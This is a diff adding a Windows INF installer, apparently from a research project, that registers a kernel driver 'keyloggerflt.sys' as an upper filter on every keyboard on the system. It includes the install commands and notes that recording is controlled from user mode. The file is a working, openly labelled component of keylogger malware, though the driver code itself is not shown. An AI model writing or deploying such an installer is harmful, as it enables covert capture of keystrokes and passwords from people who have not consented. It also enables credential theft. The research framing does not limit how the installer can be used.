@@ -1,0 +1,70 @@
+; keylogger.inf — Installs keyloggerflt.sys as an UpperFilter on the Keyboard
+; device class. Once installed, the driver attaches to every PnP keyboard
+; arrival via AddDevice; usermode controls recording via \\.\KeyLoggerFlt IOCTLs.
+;
+; Install (admin elevated, with test signing on the target machine):
+;   pnputil /add-driver keylogger.inf /install
+; Or for legacy `defaultinstall` flow:
+;   InfDefaultInstall keylogger.inf
+;
+; Reboot is required for the UpperFilters change to take effect on already
+; enumerated keyboards. Newly attached keyboards pick it up immediately.
+
+[Version]
+Signature   = "$WINDOWS NT$"
+Class       = Keyboard
+ClassGUID   = {4D36E96B-E325-11CE-BFC1-08002BE10318}
+Provider    = %ManufacturerName%
+DriverVer   = 05/10/2026,1.0.0.0
+CatalogFile = keylogger.cat
+PnpLockdown = 1
+
+[DestinationDirs]
+DefaultDestDir = 12             ; %WINDIR%\System32\Drivers
+
+[SourceDisksNames]
+1 = %DiskName%,,,""
+
+[SourceDisksFiles]
+keyloggerflt.sys = 1,,
+
+[Manufacturer]
+%ManufacturerName% = Standard,NT$ARCH$
+
+; No hardware ID — class filter applies to the entire Keyboard class via
+; UpperFilters registration in DefaultInstall, not via PnP enumeration.
+[Standard.NT$ARCH$]
+
+[DefaultInstall.NT$ARCH$]
+CopyFiles = Drivers_Dir
+AddReg    = AddReg_KeyboardUpperFilter
+
+[DefaultInstall.NT$ARCH$.Services]
+AddService = keyloggerflt,,Service_Inst
+
+[Drivers_Dir]
+keyloggerflt.sys
+
+; FLG_ADDREG_TYPE_MULTI_SZ (0x00010000) | FLG_ADDREG_APPEND (0x00000008) = 0x00010008
+; Appends our service name to the existing UpperFilters multi-sz so we coexist
+; with other keyboard upper filters (e.g., kbdhid.sys is below us already).
+[AddReg_KeyboardUpperFilter]
+HKLM,"SYSTEM\CurrentControlSet\Control\Class\{4D36E96B-E325-11CE-BFC1-08002BE10318}",\
+    UpperFilters,0x00010008,"keyloggerflt"
+
+[Service_Inst]
+DisplayName    = %ServiceName%
+ServiceType    = 1                          ; SERVICE_KERNEL_DRIVER
+StartType      = 3                          ; SERVICE_DEMAND_START (manual)
+ErrorControl   = 1                          ; SERVICE_ERROR_NORMAL
+ServiceBinary  = %12%\keyloggerflt.sys
+LoadOrderGroup = Keyboard Class
+AddReg         = Service_AddReg
+
+[Service_AddReg]
+HKR,"Parameters",,0x00010001,0
+
+[Strings]
+ManufacturerName = "Eliran Research"
+DiskName         = "KeyLogger Filter Installation Disk"
+ServiceName      = "KeyLogger Keyboard Filter"
